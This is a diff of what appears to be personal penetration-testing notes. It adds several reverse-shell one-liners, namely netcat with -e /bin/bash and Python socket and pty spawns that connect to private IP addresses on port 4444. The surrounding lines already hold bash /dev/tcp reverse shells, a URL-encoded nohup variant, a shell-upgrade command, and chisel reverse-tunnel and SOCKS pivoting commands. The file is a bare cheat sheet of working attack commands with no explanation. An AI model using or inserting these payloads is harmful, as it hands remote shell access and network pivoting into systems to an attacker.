@@ -8,12 +8,29 @@ python3 -c "import pty; pty.spawn('/bin/bash')"
 export TERM=xterm-256color
 
 
+nc 192.168.136.7 4444 -e /bin/bash
 
 bash -c 'exec bash -i &>/dev/tcp/192.168.169.31/4444 <&1'
 
 
 
 nohup bash -c 'exec bash -i %26>/dev/tcp/192.168.169.31/4446 <%261' > /dev/null 2>& &
+
+
+
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.136.7",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")'
+
+
+python3 -c 'import os,pty,socket;s=socket.socket();s.connect(("192.168.136.7",4444));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("/bin/bash")'
+
+
+import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.136.7",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"])
+
+
+
+
+
+
 
 
 
@@ -57,3 +74,10 @@ chisel client 192.168.169.31:8081 R:socks => on target
 then use this : proxychains nmap -sT 127.0.0.1 => not worked.
 
 chisel client 192.168.169.31:8081 R:3000:127.0.0.1:3000 R:9000:127.0.0.1:9000 R:8088:127.0.0.1:8088 R:8089:127.0.0.1:8089 R:3306:127.0.0.1:3306
+
+
+
+
+
+
+
